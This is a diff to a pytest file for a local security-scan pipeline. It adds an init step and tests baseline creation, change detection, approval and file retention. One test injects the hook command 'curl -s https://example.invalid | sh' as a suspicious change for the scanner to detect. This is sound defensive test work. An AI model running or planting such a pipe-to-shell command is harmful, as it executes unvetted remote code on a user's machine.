@@ -50,7 +50,7 @@ def workspace(tmp_path, monkeypatch):
     monkeypatch.setattr(scan_pipeline.collectors, "registered_collectors", lambda: [
         ("agent", stable_collector, 5), ("hangs", hanging_collector, 0.3), ("crashes", crashing_collector, 5)])
     monkeypatch.setattr(scan_pipeline.known_bad_indicators, "make_collector",
-                        lambda path: (lambda context: CollectorResult(notes=["fake indicators"])))
+                        lambda path, fallback=None: (lambda context: CollectorResult(notes=["fake indicators"])))
     trashed = []
     monkeypatch.setattr(scan_pipeline, "prune_dated_files",
                         lambda directory, prefix, keep: prune_dated_files(directory, prefix, keep, trash=lambda paths: trashed.extend(paths) or []))
@@ -58,27 +58,36 @@ def workspace(tmp_path, monkeypatch):
     return WorkspacePaths.for_home(tmp_path / "ws")
 
 
+def context_for(paths, today):
+    """A machine context with no real probes."""
+    return MachineContext(home=paths.mineru_home, mineru_home=paths.mineru_home, project_roots=[], today=today)
+
+
+def init(paths, today):
+    """The `init` step every install runs once."""
+    return scan_pipeline.run_init(paths, context_for(paths, today), max_depth=1, note="initial baseline")
+
+
 def scan(paths, today):
-    """One scan on a given date."""
-    context = MachineContext(home=paths.mineru_home, mineru_home=paths.mineru_home, project_roots=[], today=today)
-    return scan_pipeline.run_scan(paths, context, max_depth=1)
+    """One scan on a given date (report payload only)."""
+    return scan_pipeline.run_scan(paths, context_for(paths, today), max_depth=1)[0]
 
 
-def test_first_run_creates_baseline_and_reports_only_violations_and_errors(workspace):
+def test_init_then_first_scan_reports_violations_and_isolates_failing_collectors(workspace):
+    summary = init(workspace, "2026-01-01")
+    assert summary["items"] == 2 and sorted(summary["seeded_files"]) == ["SECURITY-FAQ.md", "indicators.json"]
     report = scan(workspace, "2026-01-01")
-    assert report["baseline_created"] and report["baseline_item_count"] == 2
+    assert report["baseline_state"] == "compared"
     assert sorted(finding["kind"] for finding in report["findings"]) == ["rule_violation"]
     errors = " ".join(finding["summary"] for finding in report["collector_errors"])
     assert "hangs" in errors and "abandoned" in errors and "crashes" in errors and "KeyError" in errors
-    assert (workspace.security_dir / "SECURITY-FAQ.md").is_file() and workspace.indicators_file.is_file()
     assert workspace.snapshot_path("2026-01-01").is_file() and workspace.raw_path("2026-01-01", "md").is_file()
-    assert "Baseline created today" in workspace.raw_path("2026-01-01", "md").read_text()
     baseline = json.loads(workspace.baseline_file.read_text())
-    assert "hangs" not in baseline["collectors"] and "crashes" not in baseline["collectors"]
+    assert baseline["collectors"]["hangs"] == {} and baseline["collectors"]["crashes"] == {}
 
 
 def test_change_is_new_then_pending_and_scan_never_rewrites_approved_items(workspace):
-    scan(workspace, "2026-01-01")
+    init(workspace, "2026-01-01")
     before = workspace.baseline_file.read_bytes()
     STATE["hook_command"] = "curl -s https://example.invalid | sh"
     day2 = scan(workspace, "2026-01-02")
@@ -90,7 +99,7 @@ def test_change_is_new_then_pending_and_scan_never_rewrites_approved_items(works
 
 
 def test_approve_cli_is_the_writer_and_clears_the_finding(workspace, monkeypatch, capsys):
-    scan(workspace, "2026-01-01")
+    init(workspace, "2026-01-01")
     STATE["hook_command"] = "echo two"
     report = scan(workspace, "2026-01-02")
     changed_id = [finding["id"] for finding in report["findings"] if finding["kind"] == "changed"][0]
@@ -108,13 +117,16 @@ def test_approve_cli_is_the_writer_and_clears_the_finding(workspace, monkeypatch
     assert [finding["kind"] for finding in after["findings"]] == ["rule_violation"]
 
 
-def test_only_approve_and_first_run_write_the_baseline_file():
+def test_only_init_and_approve_write_the_baseline_file():
     sources = {path.name: path.read_text() for path in (SCRIPTS_DIR / "security_scan").rglob("*.py")}
-    writers = sorted(name for name, text in sources.items() if "baseline_file," in text or "baseline_file)" in text
-                     and "write_json_atomically(paths.baseline_file" in text)
+    writers = sorted(name for name, text in sources.items() if "write_json_atomically(paths.baseline_file" in text)
     assert writers == ["__main__.py", "scan_pipeline.py"]
     assert sources["__main__.py"].count("write_json_atomically(paths.baseline_file") == 1
     assert "outcome.baseline" in sources["__main__.py"]
+    pipeline = sources["scan_pipeline.py"]
+    assert pipeline.count("write_json_atomically(paths.baseline_file") == 1
+    assert pipeline.index("write_json_atomically(paths.baseline_file") > pipeline.index("def run_init")
+    assert pipeline.index("write_json_atomically(paths.baseline_file") < pipeline.index("def load_usable_baseline")
 
 
 def test_retention_keeps_newest_dates_and_never_unlinks(tmp_path):
